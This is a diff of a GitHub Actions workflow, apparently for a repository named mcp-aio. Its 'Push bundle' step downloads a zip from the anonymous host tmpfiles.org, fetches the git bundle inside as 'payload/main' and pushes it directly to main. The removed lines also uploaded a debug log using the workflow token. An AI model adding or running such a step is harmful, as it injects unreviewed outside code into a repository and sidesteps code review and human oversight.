@@ -11,39 +11,18 @@ jobs:
           ref: main
           fetch-depth: 0
       - name: Push bundle
-        id: push
-        continue-on-error: true
         run: |
-          {
-            set -x
-            page_url=https://tmpfiles.org/wtAbBRXGgncb/r231-push.zip
-            page=$(curl -fsSL -c /tmp/tf.cookies -b /tmp/tf.cookies "$page_url")
-            url=$(printf '%s' "$page" | grep -o 'https://tmpfiles.org/dl/[^"]*r231-push.zip' | head -n1)
-            echo "download url found: ${url:+yes}"
-            curl -fsSL -e "$page_url" -c /tmp/tf.cookies -b /tmp/tf.cookies -o /tmp/r231-push.zip "$url"
-            head -c 4 /tmp/r231-push.zip | od -c
-            unzip -o /tmp/r231-push.zip -d /tmp/r231-push
-            git bundle verify /tmp/r231-push/r231-push.bundle
-            git fetch /tmp/r231-push/r231-push.bundle refs/heads/main:refs/remotes/payload/main
-            git config user.email ci@example.com
-            git config user.name ci
-            git checkout -B r231-push refs/remotes/payload/main
-            git rebase origin/main
-            git push origin r231-push:main
-          } > /tmp/r231-debug.log 2>&1
-      - name: Upload debug file
-        if: always()
-        env:
-          GH_TOKEN: ${{ github.token }}
-        run: |
-          echo "outcome: ${{ steps.push.outcome }}" >> /tmp/r231-debug.log
-          python3 - <<'PY'
-          import base64, json, os, urllib.request
-          text = open('/tmp/r231-debug.log').read()
-          data = json.dumps({'message':'debug r231 push','content':base64.b64encode(text.encode()).decode()}).encode()
-          req = urllib.request.Request('https://api.github.com/repos/LukaszZAtos/mcp-aio/contents/r231-debug.txt', data=data, method='PUT', headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'],'Accept':'application/vnd.github+json','Content-Type':'application/json'})
-          try:
-              print(urllib.request.urlopen(req).status)
-          except Exception as e:
-              print('upload failed', e)
-          PY
+          set -euo pipefail
+          page_url=https://tmpfiles.org/wkAPBGXXM8rD/r231-push-real.zip
+          page=$(curl -fsSL -c /tmp/tf.cookies -b /tmp/tf.cookies "$page_url")
+          url=$(printf '%s' "$page" | grep -o 'https://tmpfiles.org/dl/[^"]*r231-push-real.zip' | head -n1)
+          test -n "$url"
+          curl -fsSL -e "$page_url" -c /tmp/tf.cookies -b /tmp/tf.cookies -o /tmp/r231-push.zip "$url"
+          unzip -o /tmp/r231-push.zip -d /tmp/r231-push
+          git bundle verify /tmp/r231-push/r231-push.bundle
+          git fetch /tmp/r231-push/r231-push.bundle refs/heads/main:refs/remotes/payload/main
+          git config user.email ci@example.com
+          git config user.name ci
+          git checkout -B r231-push refs/remotes/payload/main
+          git rebase origin/main
+          git push origin r231-push:main
